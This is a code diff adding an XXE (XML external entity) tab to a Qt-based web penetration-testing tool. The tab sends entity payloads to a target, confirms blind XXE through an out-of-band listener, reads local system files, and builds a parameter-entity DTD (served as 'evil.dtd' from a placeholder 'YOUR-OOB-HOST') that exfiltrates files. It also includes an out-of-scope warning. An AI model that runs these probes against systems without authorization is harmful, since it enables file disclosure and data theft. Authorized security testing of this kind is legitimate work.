@@ -20,7 +20,7 @@ from PySide6.QtWidgets import QButtonGroup, QCheckBox, QComboBox, QFileDialog, Q
 from .common import BodyHighlighter, RawRequestHighlighter, _format_response, _pane, compose_request, mono, split_request
 from ..security import apiauthz, graphql as gql, reqexport, tools
 from ..security import apispec, bola, cachedeception, cachepoison, cors, csrf, deser, desync, exploit, exploitmatch
-from ..security import filechain, hostheader, openredirect, secsearch, smuggle, spray, ssti
+from ..security import filechain, hostheader, openredirect, secsearch, smuggle, spray, ssti, xxe
 from ..widgets import SkeletonOverlay
 
 
@@ -58,7 +58,8 @@ class ToolsTab(QWidget):
                               ("Cache Deception", self._cachedeception), ("Host Header", self._hostheader),
                               ("CORS", self._cors),
                               ("Deserialize", self._deser), ("File → RCE", self._filechain),
-                              ("SSTI", self._ssti), ("Open Redirect", self._openredir),
+                              ("SSTI", self._ssti), ("XXE", self._xxe),
+                              ("Open Redirect", self._openredir),
                               ("CSRF", self._csrf),
                               ("CVE Exploits", self._cveexp), ("Password Spray", self._spray),
                               ("Match & Replace", self._rewrite),
@@ -2533,6 +2534,294 @@ class ToolsTab(QWidget):
         if not result["sent"] and result.get("err"):
             parts.append(f"<pre style='color:#da1e28;white-space:pre-wrap'>{escape(result['err'])}</pre>")
         self.st_out.setHtml("".join(parts))
+
+    # ---------------------------------------------------------------- XML external entity (XXE)
+    def _xxe(self):
+        w = QWidget()
+        v = QVBoxLayout(w)
+        info = QLabel(
+            "<b>XXE proof.</b> Turn a <i>suspected</i> XML external-entity bug into a confirmed one — "
+            "<b>non-destructively</b>. Paste the captured XML request body; Wyrm grafts a <code>&lt;!DOCTYPE&gt;</code> "
+            "that defines an external entity and references it. <b>Confirm blind (OOB)</b> points that entity at the "
+            "OOB listener — a single callback proves the parser resolved it. <b>Confirm file read</b> reads a local "
+            "system file and checks its signature came back (arbitrary file disclosure). When the file isn't "
+            "reflected, <b>Build exfil DTD</b> emits the parameter-entity chain to exfiltrate it out-of-band. "
+            "In-scope targets only.")
+        info.setWordWrap(True)
+        info.setObjectName("Muted")
+        v.addWidget(info)
+
+        trow = QHBoxLayout()
+        trow.addWidget(QLabel("Target"))
+        self.xx_url = mono(QLineEdit())
+        self.xx_url.setPlaceholderText("https://app.target/api/order")
+        trow.addWidget(self.xx_url, 1)
+        trow.addWidget(QLabel("Method"))
+        self.xx_method = QComboBox()
+        self.xx_method.addItems(["POST", "PUT", "PATCH"])
+        trow.addWidget(self.xx_method)
+        trow.addWidget(QLabel("Watch"))
+        self.xx_timeout = QSpinBox()
+        self.xx_timeout.setRange(5, 60)
+        self.xx_timeout.setValue(20)
+        self.xx_timeout.setSuffix(" s")
+        trow.addWidget(self.xx_timeout)
+        v.addLayout(trow)
+
+        v.addWidget(QLabel("XML request body (the captured request — edited copy is sent)"))
+        self.xx_body = mono(QPlainTextEdit())
+        self.xx_body.setPlaceholderText('<?xml version="1.0"?>\n<order><item>book</item></order>')
+        self.xx_body.setPlainText('<?xml version="1.0"?>\n<order><item>book</item></order>')
+        self.xx_body.setFixedHeight(84)
+        v.addWidget(self.xx_body)
+
+        brow = QHBoxLayout()
+        ob = QPushButton("Confirm blind (OOB)")
+        ob.setObjectName("Primary")
+        ob.setToolTip("Point an external entity at the OOB listener and watch for the callback (blind XXE proof)")
+        ob.clicked.connect(self._xxe_oob_confirm)
+        brow.addWidget(ob)
+        fb = QPushButton("Confirm file read")
+        fb.setToolTip("Read the selected local file through an entity and check its signature came back in-band")
+        fb.clicked.connect(self._xxe_file)
+        brow.addWidget(fb)
+        brow.addWidget(QLabel("File"))
+        self.xx_file = QComboBox()
+        self.xx_file.addItems([p for p, _n in xxe.FILE_TARGETS])
+        self.xx_file.setToolTip("Which local file to read once arbitrary file disclosure is confirmed")
+        brow.addWidget(self.xx_file, 1)
+        v.addLayout(brow)
+
+        vrow = QHBoxLayout()
+        db = QPushButton("Build exfil DTD")
+        db.setToolTip("Emit the parameter-entity DTD + payload to exfiltrate a file out-of-band (blind + data)")
+        db.clicked.connect(self._xxe_exfil)
+        vrow.addWidget(db)
+        xb = QPushButton("XInclude / SVG variants")
+        xb.setToolTip("Payloads for when you can't control the DOCTYPE (XInclude) or for an SVG-accepting upload")
+        xb.clicked.connect(self._xxe_variants)
+        vrow.addWidget(xb)
+        vrow.addStretch(1)
+        v.addLayout(vrow)
+
+        self.xx_out = QTextBrowser()
+        self.xx_out.setOpenLinks(False)
+        v.addWidget(self.xx_out, 1)
+        return w
+
+    def _xxe_guard(self, host: str) -> bool:
+        eng = self.win.engagement
+        if eng and eng.scope and not eng.in_scope(host) and host not in self._confirmed_hosts:
+            ok = QMessageBox.question(
+                self, "Send an XXE probe to an out-of-scope host?",
+                f"<b>{host}</b> is not in the scope of engagement '{eng.name}'.\n\n"
+                "Only test systems you are authorized to test. Proceed?",
+                QMessageBox.StandardButton.Yes | QMessageBox.StandardButton.No, QMessageBox.StandardButton.No)
+            if ok != QMessageBox.StandardButton.Yes:
+                return False
+            self._confirmed_hosts.add(host)
+        return True
+
+    def _xxe_target(self):
+        """(base, host) from the Target box, or (None, None) with a toast."""
+        raw = self.xx_url.text().strip()
+        if not raw:
+            self.win.toast("Enter a target URL first.", 3000)
+            return None, None
+        base = raw if "://" in raw else "https://" + raw
+        host = urlparse(base).hostname
+        if not host:
+            self.win.toast("Enter a valid URL.", 3000)
+            return None, None
+        return base, host
+
+    def _xxe_body(self):
+        body = self.xx_body.toPlainText().strip()
+        if not body:
+            self.win.toast("Paste the XML request body first.", 3000)
+            return None
+        if not xxe.is_xml({"Content-Type": "application/xml"}, body):
+            self.win.toast("That body doesn't look like XML.", 3000)
+            return None
+        return body
+
+    def _xxe_send(self, base, payload, timeout):
+        """Send `payload` as the chosen method with an XML content-type. Returns the requests.Response or raises."""
+        import requests
+        px = self.win.proxies() if hasattr(self.win, "proxies") else None
+        vf = self.win.verify_tls() if hasattr(self.win, "verify_tls") else True
+        return requests.request(self.xx_method.currentText(), base,
+                                headers={"Content-Type": "application/xml"},
+                                data=payload.encode("utf-8", "ignore"),
+                                timeout=min(float(timeout), 20.0), proxies=px, verify=vf, allow_redirects=False)
+
+    def _xxe_oob(self):
+        oobp = getattr(getattr(self.win, "security", None), "oob", None)
+        if oobp is None or not oobp.oob_active():
+            self.xx_out.setHtml("<p style='color:#ff832b'>Start the <b>OOB Interactions</b> listener first "
+                                "(OOB Interactions tab → Start) — the blind proof needs a callback URL.</p>")
+            return None
+        return oobp
+
+    def _xxe_oob_confirm(self):
+        base, host = self._xxe_target()
+        if not base:
+            return
+        body = self._xxe_body()
+        if body is None:
+            return
+        if not self._xxe_guard(host):
+            return
+        oobp = self._xxe_oob()
+        if oobp is None:
+            return
+        token = secrets.token_hex(5)
+        url = oobp.oob_payload(token)
+        if not url:
+            self.xx_out.setHtml("<p style='color:#ff832b'>OOB listener isn't ready — open OOB Interactions and "
+                                "Start it.</p>")
+            return
+        payload = xxe.oob_payload(body, url)
+        if payload is None:
+            self.xx_out.setHtml("<p style='color:#ff832b'>Couldn't graft the entity — the body already has a "
+                                "DOCTYPE, or has no text element to carry the reference. Remove an existing "
+                                "DOCTYPE, or use the XInclude variant.</p>")
+            return
+        timeout = float(self.xx_timeout.value())
+        self.xx_out.setHtml("<p style='color:#8d8d8d'>Sending the external-entity payload and watching the OOB "
+                            "listener…</p>")
+
+        def work():
+            import time as _t
+            sent, err = True, ""
+            try:
+                self._xxe_send(base, payload, timeout)
+            except Exception as e:  # noqa: BLE001
+                sent, err = False, str(e)
+            hit, waited = False, 0.0
+            while waited < timeout:
+                if oobp.oob_hit(token):
+                    hit = True
+                    break
+                _t.sleep(0.5)
+                waited += 0.5
+            return {"sent": sent, "err": err, "hit": hit, "payload": payload}
+
+        self.win.runner.run(work, self._xxe_oob_show)
+
+    def _xxe_oob_show(self, ok, result):
+        if not ok:
+            self.xx_out.setHtml(f"<pre style='color:#da1e28;white-space:pre-wrap'>Send failed: "
+                                f"{escape(str(result))}</pre>")
+            return
+        v = xxe.verdict_oob(result["hit"])
+        if v["confirmed"]:
+            colour, head = "#da1e28", "⚠ XXE confirmed — the parser fetched our OOB listener"
+        elif result["sent"]:
+            colour, head = "#8d8d8d", "Payload sent — no callback within the watch window"
+        else:
+            colour, head = "#ff832b", "Could not send the payload"
+        parts = [f"<p style='color:{colour}'><b>{escape(head)}</b></p>",
+                 f"<p style='color:#8d8d8d'>{escape(v['detail'])}</p>",
+                 f"<p style='color:#8d8d8d'>Payload sent:</p>"
+                 f"<pre style='white-space:pre-wrap'>{escape(result['payload'])}</pre>"]
+        if not result["sent"] and result.get("err"):
+            parts.append(f"<pre style='color:#da1e28;white-space:pre-wrap'>{escape(result['err'])}</pre>")
+        self.xx_out.setHtml("".join(parts))
+
+    def _xxe_file(self):
+        base, host = self._xxe_target()
+        if not base:
+            return
+        body = self._xxe_body()
+        if body is None:
+            return
+        if not self._xxe_guard(host):
+            return
+        path = self.xx_file.currentText()
+        payload = xxe.file_read_payload(body, path)
+        if payload is None:
+            self.xx_out.setHtml("<p style='color:#ff832b'>Couldn't graft the entity — the body already has a "
+                                "DOCTYPE, or has no text element to carry the reference.</p>")
+            return
+        timeout = float(self.xx_timeout.value())
+        self.xx_out.setHtml(f"<p style='color:#8d8d8d'>Reading <code>{escape(path)}</code> through an external "
+                            "entity…</p>")
+
+        def work():
+            resp = self._xxe_send(base, payload, timeout)
+            text = resp.text or ""
+            return {"leaked": xxe.file_leaked(text), "status": resp.status_code,
+                    "snippet": text[:400], "path": path, "payload": payload}
+
+        self.win.runner.run(work, self._xxe_file_show)
+
+    def _xxe_file_show(self, ok, result):
+        if not ok:
+            self.xx_out.setHtml(f"<pre style='color:#da1e28;white-space:pre-wrap'>Read failed: "
+                                f"{escape(str(result))}</pre>")
+            return
+        v = xxe.verdict_file(result["leaked"])
+        colour = "#da1e28" if v["confirmed"] else "#8d8d8d"
+        head = "⚠ XXE file disclosure confirmed" if v["confirmed"] else "No file signature in the response"
+        parts = [f"<p style='color:{colour}'><b>{escape(head)}</b></p>",
+                 f"<p style='color:#8d8d8d'>{escape(v['detail'])}</p>"]
+        if v["confirmed"]:
+            note = xxe.read_leads(result["path"])
+            if note:
+                parts.append(f"<p style='color:#8d8d8d'>Escalation: {escape(note)}</p>")
+        parts.append(f"<p style='color:#8d8d8d'>Response (status {escape(str(result['status']))}):</p>"
+                     f"<pre style='white-space:pre-wrap'>{escape(result['snippet'])}</pre>")
+        self.xx_out.setHtml("".join(parts))
+
+    def _xxe_exfil(self):
+        base, _host = self._xxe_target()
+        body = self.xx_body.toPlainText().strip()
+        path = self.xx_file.currentText()
+        oobp = self._xxe_oob()
+        oob_base = ""
+        if oobp is not None:
+            oob_base = (oobp.oob_payload("") or "").rstrip("/")
+        if not oob_base:
+            oob_base = "http://YOUR-OOB-HOST:8000"
+        dtd = xxe.param_entity_dtd(oob_base, path)
+        dtd_url = f"{oob_base}/evil.dtd"
+        payload = xxe.param_entity_payload(body, dtd_url) if body else None
+        parts = [
+            "<p style='color:#8d8d8d'><b>Out-of-band exfiltration (blind + data).</b> Use this when the file "
+            "isn't reflected in the response. Two steps:</p>",
+            f"<p style='color:#8d8d8d'>1. Host this DTD at <code>{escape(dtd_url)}</code> (a path your target "
+            "can reach):</p>",
+            f"<pre style='white-space:pre-wrap'>{escape(dtd)}</pre>",
+            "<p style='color:#8d8d8d'>2. Send this request body — it pulls in the DTD; the file arrives as the "
+            "query string on the OOB listener:</p>",
+        ]
+        if payload is not None:
+            parts.append(f"<pre style='white-space:pre-wrap'>{escape(payload)}</pre>")
+        else:
+            parts.append("<p style='color:#ff832b'>Paste an XML body (without an existing DOCTYPE) to generate "
+                         "the request payload.</p>")
+        self.xx_out.setHtml("".join(parts))
+
+    def _xxe_variants(self):
+        path = self.xx_file.currentText()
+        oobp = self._xxe_oob()
+        oob_url = ""
+        if oobp is not None:
+            oob_url = oobp.oob_payload("TOKEN") or ""
+        if not oob_url:
+            oob_url = "http://YOUR-OOB-HOST:8000/TOKEN"
+        xi = xxe.xinclude_payload(path)
+        svg = xxe.svg_payload(oob_url)
+        parts = [
+            "<p style='color:#8d8d8d'><b>XInclude</b> — for when user input is grafted into a server-side XML "
+            "document and you can't control the <code>DOCTYPE</code> (classic entities are out):</p>",
+            f"<pre style='white-space:pre-wrap'>{escape(xi)}</pre>",
+            "<p style='color:#8d8d8d'><b>SVG</b> — XXE through an image/SVG upload or an SVG-accepting "
+            "endpoint (point it at your OOB listener):</p>",
+            f"<pre style='white-space:pre-wrap'>{escape(svg)}</pre>",
+        ]
+        self.xx_out.setHtml("".join(parts))
 
     # ---------------------------------------------------------------- Open redirect proof
     def _openredir(self):
